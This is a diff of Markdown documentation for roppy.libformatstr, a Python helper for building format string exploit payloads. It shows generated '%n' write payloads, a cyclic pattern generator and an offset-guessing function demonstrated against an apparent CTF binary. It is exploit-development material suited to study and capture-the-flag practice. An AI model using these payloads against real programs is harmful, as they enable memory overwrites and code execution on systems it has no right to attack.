@@ -1,4 +1,4 @@
-# `roppy.libformatstr.core` - Create Format String Payload
+# `roppy.libformatstr` - Format String Exploit Made Easier
 
 The `roppy.libformatstr.core` helps you in creating format string payloads with hassle, it is based on Hellman's libformatstr. 
 
@@ -63,4 +63,34 @@ b'%4907c%9$nAAAAAA\x18\x10`\x00\x00\x00\x00\x00'
 [WARN] Payload contains NULL bytes.
 b'%4905c%9$nAAAAAA\x18\x10`\x00\x00\x00\x00\x00'
 ```
+#### `roppy.libformatstr.pattern(length: int)` 
 
+This will create a format string cyclic pattern which can be later used to find offset for write primitive later.
+
+```py
+>>> fmt_cylic(10)
+'Aa0A%1$pXX'
+>>> fmt_cylic(40)
+'Aa0Aa1Aa2Aa3Aa4Aa5Aa%1$p%5$p%9$p%13$pXXX'
+```
+
+#### `roppy.libformatstr.guess(string: str, buf_len: int, start_len: int, max_size: int)`
+
+This will return the offset of the write primitive from the given string omitted by the program after giving the cyclic pattern.
+
+
+> `start_len` and `max_size` has been already given the value of 1 and 512 and respectively.
+
+Run any format string challenge:-
+
+```
+robin@oracle:~/Pwning/fmt$ ./fmt1
+Input  :Aa0Aa1Aa2Aa3Aa4Aa5Aa%1$p%5$p%9$p%13$pXXX
+Aa0Aa1Aa2Aa3Aa4Aa5Aa0x1f40xf7fbc78a0x336141320x70243525XXX
+```
+
+Then,
+```py
+>>> guess_argnum("Aa0Aa1Aa2Aa3Aa4Aa5Aa0x1f40xf7fbc78a0x336141320x70243525XXX", 40)
+(7, 0)
+```
